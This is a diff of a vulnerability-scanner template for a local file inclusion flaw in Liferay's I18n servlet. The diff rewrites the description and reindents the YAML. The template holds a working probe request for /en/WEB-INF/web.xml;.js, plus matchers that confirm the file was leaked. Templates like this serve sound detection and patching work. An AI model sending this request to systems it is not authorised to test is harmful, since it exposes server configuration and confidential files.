@@ -4,11 +4,11 @@ info:
   name: Liferay - Local File Inclusion
   author: DhiyaneshDk
   severity: high
-  description: |
-    Liferay is vulnerable to local file inclusion in the I18n Servlet because it leaks information via sending an HTTP request to /[language]/[resource];.js (also .jsp works).
+  description: |-
+    Your Liferay system is vulnerable to local file inclusion, which means an attacker could access sensitive files on the server. This could expose confidential data. The IT team should review and apply necessary security updates to Liferay.
   remediation: Update Liferay to the latest version
   reference:
-    - https://github.com/ilmila/J2EEScan/blob/master/src/main/java/burp/j2ee/issues/impl/LiferayI18nServletResourceLeaks.java
+  - https://github.com/ilmila/J2EEScan/blob/master/src/main/java/burp/j2ee/issues/impl/LiferayI18nServletResourceLeaks.java
   classification:
     cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
     cvss-score: 7.5
@@ -23,25 +23,25 @@ info:
   tags: liferay,lfi,j2ee,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}/en/WEB-INF/web.xml;.js"
+- method: GET
+  path:
+  - "{{BaseURL}}/en/WEB-INF/web.xml;.js"
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: body
-        words:
-          - "<web-app id="
-          - "<?xml"
-        condition: and
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    words:
+    - "<web-app id="
+    - "<?xml"
+    condition: and
 
-      - type: word
-        part: header
-        words:
-          - "application/xml"
+  - type: word
+    part: header
+    words:
+    - "application/xml"
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 490a0046304402204659724597231ac5146ffbb5e2adbeafb6682cfc9fad47ef011e19ed2c1871e802201820b049829b8ac64c10ca5568bbee68059e518cd948f9ad01e75bec44c4a629:922c64590222798bb761d5b6d8e72950
